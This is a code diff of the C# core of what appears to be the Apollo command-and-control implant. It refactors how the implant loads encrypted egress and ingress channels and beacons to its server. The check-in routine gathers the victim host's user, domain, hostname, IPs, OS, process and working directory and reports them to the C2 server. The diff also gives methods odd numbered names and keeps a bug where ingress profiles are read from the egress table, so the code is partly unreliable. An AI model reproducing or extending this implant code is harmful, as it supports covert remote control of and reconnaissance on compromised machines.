@@ -30,20 +30,20 @@ namespace Apollo.Agent
             TicketManager = new KerberosTickets.KerberosTicketManager(this);
             
 
-            foreach (string profileName in Config.EgressProfiles.Keys)
+            foreach (string egressProfileName in Config.EgressProfiles.Keys)
             {
-                var map = Config.EgressProfiles[profileName];
+                var profileMap = Config.EgressProfiles[egressProfileName];
 
-                var crypto = CreateType(map.TCryptography, new object[] { Config.PayloadUUID, Config.StagingRSAPrivateKey });
-                var serializer = CreateType(map.TSerializer, new object[] { crypto });
-                var c2 = CreateType(map.TC2Profile, new object[]
+                var cryptography = CreateType4(profileMap.TCryptography, new object[] { Config.PayloadUUID, Config.StagingRSAPrivateKey });
+                var serializerInstance = CreateType4(profileMap.TSerializer, new object[] { cryptography });
+                var c2ProfileInstance = CreateType4(profileMap.TC2Profile, new object[]
                 {
-                    map.Parameters,
-                    (ISerializer)serializer,
+                    profileMap.Parameters,
+                    (ISerializer)serializerInstance,
                     this
                 });
 
-                C2ProfileManager.AddEgress((IC2Profile)c2);
+                C2ProfileManager.AddEgress((IC2Profile)c2ProfileInstance);
             }
 
             if (C2ProfileManager.GetEgressCollection().Length == 0)
@@ -51,20 +51,20 @@ namespace Apollo.Agent
                 throw new Exception("No egress profiles specified.");
             }
 
-            foreach (string profileName in Config.IngressProfiles.Keys)
+            foreach (string ingressProfileName in Config.IngressProfiles.Keys)
             {
-                var map = Config.EgressProfiles[profileName];
+                var profileMap = Config.EgressProfiles[ingressProfileName];
 
-                var crypto = CreateType(map.TCryptography, new object[] { Config.PayloadUUID, Config.StagingRSAPrivateKey });
-                var serializer = CreateType(map.TSerializer, new object[] { crypto });
-                var c2 = CreateType(map.TC2Profile, new object[]
+                var cryptography = CreateType4(profileMap.TCryptography, new object[] { Config.PayloadUUID, Config.StagingRSAPrivateKey });
+                var serializerInstance = CreateType4(profileMap.TSerializer, new object[] { cryptography });
+                var c2ProfileInstance = CreateType4(profileMap.TC2Profile, new object[]
                 {
-                    map.Parameters,
-                    (ISerializer)serializer,
+                    profileMap.Parameters,
+                    (ISerializer)serializerInstance,
                     this
                 });
 
-                C2ProfileManager.AddIngress((IC2Profile)c2);
+                C2ProfileManager.AddIngress((IC2Profile)c2ProfileInstance);
             }
         }
 
@@ -72,62 +72,62 @@ namespace Apollo.Agent
         {
             while (Alive)
             {
-                if (Checkin())
+                if (Checkin3())
                 {
-                    IC2Profile[] c2s = C2ProfileManager.GetConnectedEgressCollection();
-                    foreach(var c2 in c2s)
+                    IC2Profile[] connectedEgressProfiles = C2ProfileManager.GetConnectedEgressCollection();
+                    foreach(var egressProfile in connectedEgressProfiles)
                     {
-                        c2.Start();
+                        egressProfile.Start();
                     }
                 }
                 System.Threading.Thread.Sleep(1000);
             }
         }
 
-        private static string[] GetIPs()
+        private static string[] GetIPs1()
         {
-            var ifaces = NetworkInterface.GetAllNetworkInterfaces()
-                .Where(iface =>
-                    iface.OperationalStatus == OperationalStatus.Up && iface.NetworkInterfaceType != NetworkInterfaceType.Loopback
+            var networkInterfaces = NetworkInterface.GetAllNetworkInterfaces()
+                .Where(networkInterface =>
+                    networkInterface.OperationalStatus == OperationalStatus.Up && networkInterface.NetworkInterfaceType != NetworkInterfaceType.Loopback
                 )
-                .OrderBy(iface => iface.GetIPProperties().GatewayAddresses.ToArray().Length); // Push interfaces with a gateway to the front
+                .OrderBy(networkInterface => networkInterface.GetIPProperties().GatewayAddresses.Count); // Push interfaces with a gateway to the front
 
-            var ipaddrs = new List<string>();
-            foreach (var iface in ifaces)
+            var ipAddresses = new List<string>();
+            foreach (var networkInterface in networkInterfaces)
             {
-                var addrs = iface.GetIPProperties().UnicastAddresses;
+                var unicastAddresses = networkInterface.GetIPProperties().UnicastAddresses;
 
                 // Put the IPv4 addresses before the IPv6 addresses
-                ipaddrs.AddRange(
-                    addrs.Where(addr => addr.Address.AddressFamily == AddressFamily.InterNetwork)
-                    .Select(addr => addr.Address.ToString())
+                ipAddresses.AddRange(
+                    unicastAddresses.Where(unicastAddress => unicastAddress.Address.AddressFamily == AddressFamily.InterNetwork)
+                    .Select(unicastAddress => unicastAddress.Address.ToString())
                 );
 
-                ipaddrs.AddRange(
-                    addrs.Where(addr => addr.Address.AddressFamily == AddressFamily.InterNetworkV6)
-                    .Select(addr => addr.Address.ToString())
+                ipAddresses.AddRange(
+                    unicastAddresses.Where(unicastAddress => unicastAddress.Address.AddressFamily == AddressFamily.InterNetworkV6)
+                    .Select(unicastAddress => unicastAddress.Address.ToString())
                 );
             }
 
-            return [.. ipaddrs];
+            return [.. ipAddresses];
         }
 
-        private static string GetOSVersion()
+        private static string GetOSVersion2()
         {
             return Registry.GetValue(@"HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion", "ProductName", "").ToString() + " " + Registry.GetValue(@"HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion", "ReleaseId", "");
         }
 
-        private bool Checkin()
+        private bool Checkin3()
         {
-            CheckinMessage msg = new CheckinMessage()
+            CheckinMessage checkinMessage = new CheckinMessage()
             {
                 Action = "checkin",
-                OS = $"{GetOSVersion()} {Environment.OSVersion.Version}",
+                OS = $"{GetOSVersion2()} {Environment.OSVersion.Version}",
                 User = Environment.UserName,
                 Host = Dns.GetHostName(),
                 PID = System.Diagnostics.Process.GetCurrentProcess().Id,
                 ProcessName = System.Diagnostics.Process.GetCurrentProcess().ProcessName,
-                IPs = GetIPs(),
+                IPs = GetIPs1(),
                 UUID = UUID,
                 Architecture = IntPtr.Size == 8 ? "x64" : "x86",
                 Domain = Environment.UserDomainName,
@@ -136,35 +136,32 @@ namespace Apollo.Agent
                 ExternalIP = "",
                 Cwd= Directory.GetCurrentDirectory(),
             };
-            IC2Profile connectProfile = null;
-            bool bRet = false;
-            foreach(var profile in C2ProfileManager.GetEgressCollection())
+            bool connected = false;
+            foreach(var egressProfile in C2ProfileManager.GetEgressCollection())
             {
                 try
                 {
-                    if (profile.Connect(msg, delegate (MessageResponse r)
+                    if (egressProfile.Connect(checkinMessage, delegate (MessageResponse response)
                     {
-                        connectProfile = profile;
-                        UUID = r.ID;
-                        bRet = true;
-                        return bRet;
+                        UUID = response.ID;
+                        connected = true;
+                        return true;
                     }))
                     {
                         break;
                     }
-                } catch(Exception ex)
+                } catch
                 {
                     
                 }
             }
-            return bRet;
+            return connected;
 
         }
 
-        private object CreateType(Type t, object[] args)
+        private object CreateType4(Type targetType, object[] constructorArgs)
         {
-            var ctors = t.GetConstructors();
-            return ctors[0].Invoke(args);
+            return Activator.CreateInstance(targetType, constructorArgs);
         }
 
         public override void Exit()
